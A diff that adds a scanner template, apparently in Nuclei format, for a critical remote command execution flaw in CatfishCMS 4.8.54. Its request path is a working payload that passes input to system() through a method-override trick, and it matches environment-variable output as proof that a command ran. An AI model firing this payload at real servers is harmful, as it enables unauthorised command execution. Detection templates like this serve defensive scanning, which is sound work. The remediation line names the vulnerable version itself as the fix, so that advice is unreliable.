@@ -1,0 +1,47 @@
+id: CNVD-2019-06255
+name: CatfishCMS - Remote Command Execution
+author: Lark-Lab
+severity: critical
+description: CatfishCMS 4.8.54 contains a remote command execution vulnerability in the "method" parameter.
+tags:
+- cnvd
+- cnvd2019
+- rce
+- catfishcms
+- vuln
+- nuclei
+references:
+- https://its401.com/article/yun2diao/91344725
+- https://github.com/xwlrbh/Catfish/issues/4
+info:
+  cwe-id: CWE-77
+  cvss-score: 10
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:H
+  remediation: Upgrade to CatfishCMS version 4.8.54 or later.
+  imported-from: nuclei
+  limitations: Every step is sent even when an earlier one did not match; it is reported only when all of them did.
+requests:
+- method: GET
+  path:
+  - /
+  redirects: false
+- method: GET
+  path:
+  - /s=set&_method=__construct&method=*&filter[]=system
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - OS
+    - PATH
+    - SHELL
+    - USER
+  - type: status
+    status:
+    - 200
+  - type: dsl
+    condition: and
+    dsl:
+    - contains(body_1, "content=\"Catfish CMS")
